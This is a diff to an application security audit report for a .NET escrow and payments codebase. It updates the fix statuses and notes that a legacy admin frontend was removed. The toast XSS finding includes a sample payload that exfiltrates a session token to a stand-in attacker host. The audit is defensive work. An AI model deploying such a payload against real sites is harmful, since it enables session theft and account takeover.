@@ -2,7 +2,7 @@
 
 **Auditor:** Expert application security review (automated code analysis)
 **Date:** August 1, 2026
-**Scope:** Full codebase — `src/` (.NET 10 backend: PayGuard.Web, PayGuard.AdminApi, PayGuard.Identity, PayGuard.Escrow, PayGuard.Payments, PayGuard.Dispute, PayGuard.Notifications, PayGuard.KYC, PayGuard.Shared), `tests/`, and front-end assets (`wwwroot/app/*.js`, `wwwroot/admin/*.js`, `index.html`).
+**Scope:** Full codebase — `src/` (.NET 10 backend: PayGuard.Web, PayGuard.AdminApi, PayGuard.Identity, PayGuard.Escrow, PayGuard.Payments, PayGuard.Dispute, PayGuard.Notifications, PayGuard.KYC, PayGuard.Shared), `tests/`, and front-end assets (`wwwroot/app/*.js`, `index.html`, and the React admin under `src/PayGuard.AdminWeb/src`). The vanilla `wwwroot/admin/*.js` files reviewed here were removed 2026-11-07; their findings are retained as history.
 **Method:** Static analysis scan for OWASP Top 10 (injection, XSS, path traversal), hardcoded secrets, cryptographic weaknesses, and broken access control, with manual verification of each finding against the actual code path.
 
 ---
@@ -27,7 +27,7 @@
 | **#1 Predictable password RNG** | ✅ **Fixed** | `GenerateStrongPassword` now uses `RandomNumberGenerator.GetInt32`; regression tests in `tests/PayGuard.AdminApi.Tests/GenerateStrongPasswordTests.cs`. Related mock RNG swaps done in `PaystackClient`, `MockFlowController`, `MockController`. |
 | **#2 Hardcoded OTP + universal bypass** | ✅ **Fixed** | `OtpService` generates crypto OTPs (`GetInt32(100_000, 1_000_000)`); the `"1111"` universal code is now gated behind explicit `Otp:AllowMockValidation=true` config (default off; documented in `.env.example` and `appsettings.json`) **AND a per-environment Production gate** — the shortcut is dead in Production even if the flag is misconfigured (`OtpService` compares `IHostEnvironment.EnvironmentName` against `Environments.Production`). Tests in `tests/PayGuard.Identity.Tests/OtpServiceTests.cs` (incl. Production-dead regression). |
 | **#3 Hardcoded admin bootstrap** | ✅ **Fixed** | Seed reads `Admin:BootstrapPassword` (documented in `.env.example` + `appsettings.json`); if unset, a strong random password is generated and **logged once at startup** with a change-immediately warning; `MustChangePassword=true` set on the seeded admin. **Enforced:** `JwtService` stamps a `must_change_password` claim, `MustChangePasswordFilter` returns 403 for all admin actions until the password is rotated, and `POST /api/v1/admin/auth/change-password` (admin UI force-change screen) clears the flag and revokes all sessions. |
-| **#4 Toast XSS** | ✅ **Fixed** | `showToast` in `index.html` now renders the message via `textContent` (no HTML parsing). `app.js` and `admin.js` toasts already used `textContent`. |
+| **#4 Toast XSS** | ✅ **Fixed** | `showToast` in `index.html` now renders the message via `textContent` (no HTML parsing); the web toast in `app.js` already did. |
 | **#5 Unauthenticated DTMF mock** | ✅ **Fixed** | `POST /api/delivery/mock-enter-dtmf` no longer `[AllowAnonymous]` (requires a customer JWT), gated behind `[MockOnly]` (404 in Production unless `Mock:Enabled=true`), and strictly rate-limited via a dedicated `DtmfMock` policy. Route: `POST /api/v1/delivery/mock-enter-dtmf`. |
 | **#6 CORS wildcard fallback** | ✅ **Fixed** | Both `Program.cs` files now **fail closed**: `*` is rejected at startup in Production, unset origins deny all cross-origin requests, and explicit origins are pinned (`appsettings.Production.json` + `.env.example`). |
 | **#7 Mock controllers in prod** | ✅ **Fixed** | `MockFlowController` (`/api/v1/mock`) and `MockController` (`/api/v1/admin/mock`) carry `[MockOnly]` — 404 in Production unless `Mock:Enabled=true`; startup warning logged when mock endpoints are mounted outside Development/Staging. |
@@ -129,10 +129,10 @@ existingUser.MustChangePassword = true;
 ---
 
 ### 4. Unescaped HTML Injection in Toast Sink - [Severity: Medium]
-* **Location:** `index.html` (Lines `2293`-`2308`, `showToast`); also reviewed `src/PayGuard.AdminApi/wwwroot/admin/admin.js` and `src/PayGuard.Web/wwwroot/app/*.js` (many `innerHTML` assignments)
+* **Location:** `index.html` (Lines `2293`-`2308`, `showToast`); also reviewed the legacy `src/PayGuard.AdminApi/wwwroot/admin/admin.js` (removed 2026-11-07) and `src/PayGuard.Web/wwwroot/app/*.js` (many `innerHTML` assignments)
 * **Impact:** `showToast(message, ...)` interpolates `message` directly into `innerHTML` with no escaping. If any server response field (error message, user-controlled display name, transaction description, dispute reason) is passed to `toast()`/`showToast()`, an attacker-controlled string is executed as HTML in the victim's session — stored/reflected XSS that can steal JWTs (held in localStorage) and perform account takeover.
 * **Exploit Scenario:** A buyer sets a transaction `description` containing `<img src=x onerror="fetch('//evil.com/?c='+localStorage.getItem('token'))">`. If that field ever flows into `showToast()`/`toast()` (e.g., an error message echoing the description), the markup executes and exfiltrates the victim's token. Note: `showToast` is the **confirmed unescaped sink**; the rest of the app uses `esc()`/`escapeHtml()` consistently, but every `innerHTML`/`outerHTML` assignment should be re-audited with a concrete server-field → sink data-flow before relying on it.
-* **Remediation:** Always escape interpolated values. The codebase already has `esc()` (`app.js` Line `83`) and `escapeHtml()` (`admin.js` Line `274`) — use them consistently in **every** string-interpolated `innerHTML`, including `showToast` and the toast in `app.js`. Prefer building DOM nodes with `textContent` for dynamic text.
+* **Remediation:** Always escape interpolated values. The codebase already has `esc()` (`app.js` Line `83`) — use it consistently in **every** string-interpolated `innerHTML`, including `showToast` and the toast in `app.js`. The React admin escapes text by default via JSX. Prefer building DOM nodes with `textContent` for dynamic text.
 * **Secure Code Example:**
 ```javascript
 function showToast(message, type) {
@@ -224,7 +224,7 @@ return RandomNumberGenerator.GetInt32(0, 1_000_000).ToString("D6");
 | **Crypto RNG** | Delivery PINs and Escrow IDs use `RandomNumberGenerator.Fill`; `EscrowIdGenerator` uses restricted alphabet + checksum. | ✅ Safe (minor bias, see #8) |
 | **Path Traversal** | Only `.env` loading with `Path.GetFullPath` on fixed candidates; no user-controlled file paths in file APIs; KYC uploads are not written to disk by the scanned controllers. | ✅ Safe |
 
-> **Note:** "Settlement velocity — exposed on the admin dashboard" in `docs/history/missing.md` means computed in `DashboardService` (`AverageSettlementVelocityHours`); confirm the admin.js render actually displays the field before relying on the dashboard surface.
+> **Note:** "Settlement velocity — exposed on the admin dashboard" in `docs/history/missing.md` means computed in `DashboardService` (`AverageSettlementVelocityHours`); confirm the React admin dashboard (`Dashboard.tsx`) actually displays the field before relying on the dashboard surface.
 
 ---
 
